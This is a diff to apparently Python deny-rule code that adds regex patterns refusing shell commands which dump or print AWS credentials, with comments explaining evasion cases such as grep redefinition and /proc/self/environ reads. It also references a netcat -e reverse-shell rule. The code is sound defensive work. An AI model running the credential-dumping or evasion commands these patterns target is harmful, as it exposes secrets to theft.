@@ -78,6 +78,98 @@ _AWS_TEXT_VAR_SELECTOR = _AWS_VAR_SELECTOR.replace(
 # the ``env`` prefix inside it.
 _ENV_DUMP_VERBS = r"(?:environ|printenv|typeset|export\s+-p|env|set)"
 
+# Where one command ends and the next can begin, as a character class body: a
+# newline, ``;``, ``&`` (``&&`` and a background ``&``), ``|`` (``||``, ``|&``),
+# ``(`` (a sub-shell, ``$(``, ``<(``), a backquote and ``{`` (a group, ``${ cmd;}``).
+# Quote-unaware on purpose, like ``_CMD_SPLIT_RE``: one of these inside a quoted
+# argument starts a segment too, which can only add a refusal, never remove one.
+_COMMAND_BREAKS = r"\n;&|(`{"
+
+# ``grep``, ``egrep`` or ``fgrep`` as the first word of a segment. These three have no
+# flag that runs a helper (``rg --pre`` and ``ack --pager`` do, which is why the
+# search-operand exception in ``denied_rules`` trusts the same three and no others).
+# Leading whitespace stays in this segment: a newline starts a separate scan.
+_GREP_HEAD = r"[^\S\n]*[ef]?grep(?=\s)"
+
+# Where a segment starts: the start of the text, or a command break. kiro-cli titles
+# a shell call ``Running: <command>`` and the deny tiers judge that title as a
+# subject of its own, so ONE exact leading ``running: `` is read through, as
+# ``denied_rules._exception_applies`` does: the title gets the verdict of the command
+# it displays. The two start-of-text branches exclude each other, so a rule cannot
+# back out of the prefix and read the title as a command that grep does not head.
+_SEGMENT_START = rf"(?:^(?!running: )|^running: |[{_COMMAND_BREAKS}])"
+
+# Text in COMMAND POSITION: anywhere in a segment that grep does not head. The rule
+# built on it needs its first word to RUN (an interpreter), and grep runs none of its
+# words, so a search FOR those words is text.
+#
+# This is deliberately not "the first word of a segment". A wrapper can be any word
+# (``sudo``, ``command``, ``exec``, ``nohup``, ``time``, ``xargs``, ``uv run``,
+# ``timeout 5``, ``aws-vault exec p --``), and so can a prefix (``then``, ``do``,
+# ``!``, ``X=1``), so an anchor that lists them fails OPEN on the next one; a
+# repeated ``X=1`` group is also a shape ``is_safe_user_regex`` refuses to publish.
+# Naming the one head that is known not to run its words fails CLOSED instead.
+_COMMAND_POSITION = rf"{_SEGMENT_START}(?!{_GREP_HEAD})[^{_COMMAND_BREAKS}]*?"
+
+# grep's options and its SEARCH PATTERN: the head, every leading word that begins
+# with ``-``, then the first word that does not (one quoted string counts as one
+# word). grep prints neither: that word is the pattern, or the pattern file of a
+# ``-f`` before it. A redirect ends the word, so ``grep ''</proc/self/environ`` does
+# not hide the file in it, and a bare ``--`` is not read as an option, because the
+# word after it is the pattern whatever it begins with. Each part can match one way
+# only, so a rule cannot back out of it to read the same text as something else.
+#
+# No part crosses a command break, quoted or not (the blank before the pattern word
+# is any whitespace but a newline, which is a break). The matcher keeps the FIRST match
+# of a rule's opening fragment and searches for the rest after it, so a pattern word
+# that ran on over a ``|`` would carry the opening past the very pipe the dump rules
+# look for next (``grep q|env|grep -e AWS_SECRET -e set``). A quoted pattern that
+# holds a break is therefore not skipped at all, which costs nothing: the break
+# inside it already starts a segment of its own.
+_GREP_SEARCH_WORDS = (
+    _GREP_HEAD
+    + rf"(?:(?!\s[^\s-]|\s--\s)[^{_COMMAND_BREAKS}])*"
+    + rf"[^\S\n](?:'[^'{_COMMAND_BREAKS}]*'|\"[^\"{_COMMAND_BREAKS}]*\"|[^\s'\"<>{_COMMAND_BREAKS}-])"
+    + rf"[^\s<>{_COMMAND_BREAKS}]*(?=[\s<>{_COMMAND_BREAKS}]|$)"
+)
+
+# Text that can DUMP: as ``_COMMAND_POSITION``, except that in a segment grep heads
+# only its options and search pattern are skipped. grep opens the files it is given,
+# and ``/proc/<pid>/environ`` is one, so a dump verb after the search pattern still
+# counts (``grep -a '' /proc/self/environ | grep AWS_S``). A grep segment whose words
+# cannot be read this way is not skipped at all.
+_DUMP_POSITION = (
+    _SEGMENT_START + rf"(?:{_GREP_SEARCH_WORDS}|(?!{_GREP_SEARCH_WORDS}))"
+    rf"[^{_COMMAND_BREAKS}]*?"
+)
+
+# The same text gives grep, egrep or fgrep another meaning: a shell function, an
+# alias or a ``hash -p`` entry of that name. ``grep(){ "$@"; }; grep env | ...``
+# runs ``env``, so after such a line the head word proves nothing. The narrowed
+# rules count the redefinition itself as their first word: they answer as they did
+# before the narrowing whenever a dump verb or an interpreter follows, and the cost
+# is that a text which redefines grep and then pipes anything to an AWS filter is
+# refused. Only a redefinition spelled plainly is seen. The run before the name is
+# bounded so a long line of ``alias`` words is not rescanned from each one.
+#
+# An alias whose value is one plain grep invocation (``alias grep='grep --color=auto'``,
+# ``alias grep="grep -n"``, ``alias grep=grep``) gives grep no other meaning and does
+# not count. A value that holds a command break, a ``$`` or a backslash, or runs on
+# past its closing quote, is not plain.
+_GREP_ALIAS_PLAIN = (
+    rf"(?:'[ef]?grep(?:[^\S\n][^'{_COMMAND_BREAKS}]*)?'"
+    rf"|\"[ef]?grep(?:[^\S\n][^\"$\\{_COMMAND_BREAKS}]*)?\""
+    r"|[ef]?grep)"
+    rf"(?![^\s{_COMMAND_BREAKS}])"
+)
+_GREP_REBOUND = (
+    r"(?:(?<![\w.-])[ef]?grep\s*\(\s*\)"
+    r"|(?<![\w-])function\s+[ef]?grep(?![\w-])"
+    rf"|(?<![\w-])alias\s[^{_COMMAND_BREAKS}]{{0,200}}?(?<![\w./-])[ef]?grep="
+    rf"(?!{_GREP_ALIAS_PLAIN})"
+    rf"|(?<![\w-])hash\s[^{_COMMAND_BREAKS}]{{0,200}}?(?<![\w./-])[ef]?grep(?![\w-]))"
+)
+
 # An environment dump PIPED through a text filter that selects AWS variables.
 # Backs the disableable ``credential-exfil-env-grep-aws`` rule, which the always-on
 # keystone re-enforces by id (``_ENV_CRED_SHARED_RULE_IDS``) so the two tiers cannot
@@ -98,6 +190,10 @@ _ENV_DUMP_VERBS = r"(?:environ|printenv|typeset|export\s+-p|env|set)"
 # A ``|`` must appear between the dump and the filter, which is what keeps ``env``
 # as a wrapper (``env FOO=1 cmd``), ``set -e; grep AWS_ file.txt`` and
 # ``cat .env; grep AWS_ config.py`` out.
+# * the dump verb must not be a word grep SEARCHES FOR (``_DUMP_POSITION``):
+#   ``git log | grep -i 'env' | grep AWS`` and ``grep -n set f | sed -n '/AWS_SECRET/p'``
+#   read text and dump nothing. Every other position still counts, wrappers
+#   included, and so does a file grep is handed after its pattern.
 #
 # The gaps are deliberately plain ``.*`` -- ordered existence across the text (the
 # matcher crosses line breaks), with no statement or pipeline-stage scoping.
@@ -118,15 +214,16 @@ _ENV_DUMP_VERBS = r"(?:environ|printenv|typeset|export\s+-p|env|set)"
 # it just as well and are equally unmatched. The output layer's
 # ``redact_credentials`` (AKIA/ASIA plus high-entropy detection) is what stands
 # between that shape and a chat surface.
+_ENV_DUMP_START = rf"(?:{_DUMP_POSITION}(?<![\w-]){_ENV_DUMP_VERBS}(?!\w)|{_GREP_REBOUND})"
 _ENV_DUMP_GREP_AWS_PATTERN = (
-    rf"(?<![\w-]){_ENV_DUMP_VERBS}(?!\w)"
+    _ENV_DUMP_START
     + r".*\|.*"
     + r"(?<![\w-])[a-z0-9]{0,5}grep(?!\w)"
     + r".*"
     + _AWS_TEXT_VAR_SELECTOR
 )
 _ENV_DUMP_AWK_SED_AWS_PATTERN = (
-    rf"(?<![\w-]){_ENV_DUMP_VERBS}(?!\w)"
+    _ENV_DUMP_START
     + r".*\|.*"
     + r"(?<![\w-])(?:[gmn]?awk|g?sed|ssed)(?!\w)"
     + r".*"
@@ -140,6 +237,98 @@ _ENV_DUMP_AWK_SED_AWS_PATTERN = (
 # which is why this pattern uses the whole-word alternation and the piped form
 # (``printenv | grep ...``) is ``_ENV_DUMP_GREP_AWS_PATTERN``'s job.
 _PRINTENV_AWS_SECRET_PATTERN = r"(?<![\w-])printenv(?!\w).*AWS_" + _AWS_SECRET_VAR_NAMES
+
+# A Python interpreter in command position, then the SDK's credentials module.
+# The interpreter word may carry a prefix or a version (``ipython``, ``python3.12``,
+# ``/usr/bin/python3``) but must END as a command word does. ``/`` after it makes it
+# a folder (``python3.12/site-packages/botocore/credentials.py``, which a ``grep`` or
+# ``wc`` of the SDK's source names), ``=`` makes it a variable (``PYTHONPATH=``), and
+# a rule id (``...-python-botocore-credentials``) is one word with no interpreter in it.
+# A redefinition of grep counts as the first word too (``_GREP_REBOUND``), as a
+# branch of its own. It must not sit inside the command-position branch: its span
+# runs from ``alias`` or ``hash`` to a later ``grep``, so a decoy ``hash`` before a
+# real interpreter word would carry the opening past the payload
+# (``env -u hash python3 -c 'import botocore.credentials ... as grep'``).
+#
+# One gap between the matcher and this regex is left, and it holds no payload. The
+# matcher keeps the FIRST match of the opening. In one segment that holds a
+# redefinition, then ``botocore``, then an interpreter word, that first match is
+# the interpreter word, so the matcher finds no ``botocore`` after it while the
+# whole regex would back up to the redefinition. Nothing in such a segment runs:
+# its words are the arguments of ``alias`` or ``hash``.
+# Start at the word's left bound and stop its prefix at the first ``python``.
+# Each word then has one candidate interpreter, even if it repeats that literal;
+# a rejected folder or assignment cannot retry overlapping suffixes of the word.
+_PYTHON_BOTOCORE_CREDENTIALS_PATTERN = (
+    rf"(?:{_COMMAND_POSITION}(?<![\w.-])(?:(?!python)[\w.-])*"
+    rf"python[\w.-]*(?![\w./=-])|{_GREP_REBOUND})" + r".*botocore.*credentials"
+)
+
+# The option run every ``aws <service> <verb>`` row in this catalog uses, spelled the
+# same so ``denied_rules._linearize_deny_pattern`` rewrites it to its linear form.
+_CLI_FLAG_RUN = r"(?:\s+--?[a-z-]+(?:[= ]\S+)?)*"
+
+# Commands whose OUTPUT is a credential. Speed bumps, not a fence: each refuses the
+# plain command, and a script, another spelling or the file tools can still reach the
+# same bytes. Their program word must be the FIRST WORD of a command, so that a
+# search, a commit message or a config line that only mentions the words is not
+# refused: a false refusal costs more here than a missed spelling.
+#
+# The first word of a command: a segment start, blanks, at most one wrapper word, at
+# most three ``NAME=value`` prefixes, then an optional path (``/usr/local/bin/aws``).
+# Each prefix is its own optional group, written out rather than repeated, because
+# ``is_safe_user_regex`` refuses a repeated group that holds a quantifier. No part
+# crosses a newline or another command break, so each segment is read once. Any other
+# wrapper (``timeout 5``, ``aws-vault exec p --``, ``bash -c '…'``) is not reached.
+_COMMAND_START = (
+    _SEGMENT_START
+    + r"[^\S\n]*"
+    + r"(?:(?:sudo|command|exec|env|nohup|time)[^\S\n]+)?"
+    + rf"(?:\w+=[^\s{_COMMAND_BREAKS}]*[^\S\n]+)?" * 3
+    + rf"(?:[^\s'\"<>={_COMMAND_BREAKS}]*/)?"
+)
+# What may follow the last word of such a command: blanks, then the end of the text,
+# a command break, a redirect, ``)`` or an option. None of the three programs takes a
+# bare operand there (a redirect may name its descriptor, ``2>``), so a quote (``'x|ada credentials print'``) or a bare word (the
+# gate's quote-stripped view of that segment, ``ada credentials print docs/``) means
+# the text only mentions the command. The blank run sits in a look-ahead and stops at
+# a newline, so it is read once per candidate.
+_WORD_END = rf"(?=[^\S\n]*(?:$|\d*[<>]|[){_COMMAND_BREAKS}])|[^\S\n]+-)"
+_AWS_CONFIGURE = _COMMAND_START + r"aws" + _CLI_FLAG_RUN + r"\s+configure" + _CLI_FLAG_RUN
+_AWS_EXPORT_CREDENTIALS_PATTERN = _AWS_CONFIGURE + r"\s+export-credentials" + _WORD_END
+# ``get`` of a key that holds a secret or a token, bare or dotted
+# (``profile.dev.aws_session_token``), as one whole word, bare or quoted. ``region``,
+# ``aws_access_key_id``, ``sso_session`` and ``web_identity_token_file`` name no
+# secret and are not matches, and neither is the value of ``--profile``
+# (``--profile secrets-prod region``). The look-ahead finds the secret word once per
+# key, so a long key is read in one pass.
+_AWS_SECRET_KEY = r"(?=[\w.]*(?:secret|session_token|security_token))[\w.]+"
+_AWS_CONFIGURE_GET_SECRET_PATTERN = (
+    _AWS_CONFIGURE
+    + r"\s+get"
+    + _CLI_FLAG_RUN
+    + r"\s+(?<!--profile\s)"
+    + rf"(?:'{_AWS_SECRET_KEY}'|\"{_AWS_SECRET_KEY}\"|{_AWS_SECRET_KEY})"
+    + _WORD_END
+)
+_ADA_CREDENTIALS_PRINT_PATTERN = (
+    _COMMAND_START
+    + r"ada"
+    + _CLI_FLAG_RUN
+    + r"\s+credentials"
+    + _CLI_FLAG_RUN
+    + r"\s+print"
+    + _WORD_END
+)
+# A file printer or copier handed the file ``AWS_SHARED_CREDENTIALS_FILE`` names, as
+# its first operand and in the variable's shell spelling. The literal path is not
+# matched: no row here matches a path (see the note below).
+_PRINT_SHARED_CREDENTIALS_FILE_PATTERN = (
+    _COMMAND_START
+    + r"(?:cat|tac|nl|head|tail|less|more|strings|base64|xxd|od|cp)"
+    + _CLI_FLAG_RUN
+    + r"\s+['\"]?\$\{?AWS_SHARED_CREDENTIALS_FILE(?!\w)"
+)
 
 # netcat with a program to execute -- ``nc -e /bin/sh host port`` -- with ``nc``
 # required to BEGIN a token. ``rsync -e ssh`` ENDS in exactly the letters
@@ -170,11 +359,19 @@ _NETCAT_EXEC_PATTERN = r"(?<![\w.-])(?<!\w=)nc\s+-e"
 # secret, so the global secret scrub leaves both in an agent child's environment (the AWS CLI
 # and SDKs read them); ``acp.client._apply_pod_home_remap`` drops both for a pod child.
 #
-# Two rules are deliberately ABSENT here, and the reasoning is worth keeping
+# Two general rules are deliberately ABSENT here, and the reasoning is worth keeping
 # because it generalizes to any future "deny the variable name" proposal: a
 # shell dereference (``$NAME``, ``${NAME}``, ``%NAME%``, ``!NAME!``,
 # ``$env:NAME``) and an inline-interpreter environment lookup
 # (``os.environ['NAME']``).
+#
+# One narrow row does exist: ``credential-exfil-print-shared-credentials-file``
+# refuses a plain file printer handed ``$AWS_SHARED_CREDENTIALS_FILE``
+# (docs/request-for-change/rfc-aws-owner-granted-access.md, M10). It answers the
+# objection below by what it claims, not by what it covers: its description and
+# security.md call it a speed bump for the plain command and name the literal path,
+# a substitution and a script as not matched. It is not a fence and the reasoning
+# below still rules out growing it into one.
 #
 # Such a rule is only reachable at all when something EXPORTS one of these
 # names into an agent child pinned at the real home, which would make the name
